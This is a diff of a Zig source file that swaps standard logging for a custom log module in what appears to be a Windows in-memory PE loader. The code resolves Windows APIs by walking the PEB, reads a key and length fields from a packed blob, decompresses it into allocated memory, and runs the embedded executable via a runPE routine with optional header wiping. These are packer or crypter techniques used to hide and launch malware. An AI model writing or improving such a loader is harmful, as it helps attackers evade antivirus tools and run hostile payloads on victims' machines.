@@ -1,20 +1,16 @@
 const std = @import("std");
-const builtin = @import("builtin");
 const windows = std.os.windows;
-const st = @import("struct.zig");
+const st = @import("pe.zig");
 const depack = @import("depack.zig");
 const wire = @import("wire");
 const peb = @import("peb.zig");
 const ldrp = @import("ldrp.zig");
-pub const std_options: std.Options = .{
-    .log_level = if (builtin.output_mode == .Exe) .info else .err,
-};
-
+const log = @import("log.zig");
 pub export fn go(data: [*c]u8) void {
     var apis = ApiAddr{};
-    std.log.info("[+]getApi", .{});
+    log.print("[+]getApi", .{});
     if (!peb.resolve(ApiAddr, &apis)) {
-        std.log.info("[x]apis not found", .{});
+        log.print("[x]apis not found", .{});
         return;
     }
 
@@ -22,14 +18,14 @@ pub export fn go(data: [*c]u8) void {
     const info = data[0..wire.pe_info_len];
     const rlen: usize = wire.rd32(info, wire.rawlen_off);
     const packlen: usize = wire.rd32(info, wire.packlen_off);
-    if (rlen <= packlen) {
+    if (!wire.lengthsValid(rlen, packlen)) {
         apis.ExitProcess.?(-1);
     }
     const keyBytes = info[wire.key_off..][0..wire.key_len];
     const wipeHeader = info[wire.wipe_off];
-    std.log.info("[+]parse info", .{});
-    std.log.info("[+] keyBytes: {s}", .{std.fmt.fmtSliceHexLower(keyBytes)});
-    std.log.info("[+] reallen:{} packlen:{} wipeheader:{}", .{ rlen, packlen, wipeHeader });
+    log.print("[+]parse info", .{});
+    log.print("[+] keyBytes: {s}", .{std.fmt.fmtSliceHexLower(keyBytes)});
+    log.print("[+] reallen:{} packlen:{} wipeheader:{}", .{ rlen, packlen, wipeHeader });
     var newdata = apis.VirtualAlloc.?(
         0,
         packlen,
@@ -50,7 +46,7 @@ pub export fn go(data: [*c]u8) void {
         windows.MEM_COMMIT | windows.MEM_RESERVE,
         windows.PAGE_READWRITE,
     );
-    std.log.info("[+]decompress src:0x{X} dst:0x{X}", .{
+    log.print("[+]decompress src:0x{X} dst:0x{X}", .{
         @intFromPtr(inst.ptr),
         @intFromPtr(unpck),
     });
@@ -218,9 +214,9 @@ inline fn callEntry(img: *const PeImage, wipe_header: bool) i32 {
 }
 
 inline fn runPE(apis: *ApiAddr, inst: []u8, wipe_header: bool) i32 {
-    std.log.info("[+]runPE", .{});
+    log.print("[+]runPE", .{});
     const img = mapImage(apis, inst) orelse {
-        std.log.info("[x]alloc error", .{});
+        log.print("[x]alloc error", .{});
         return -2;
     };
     copyImage(&img);
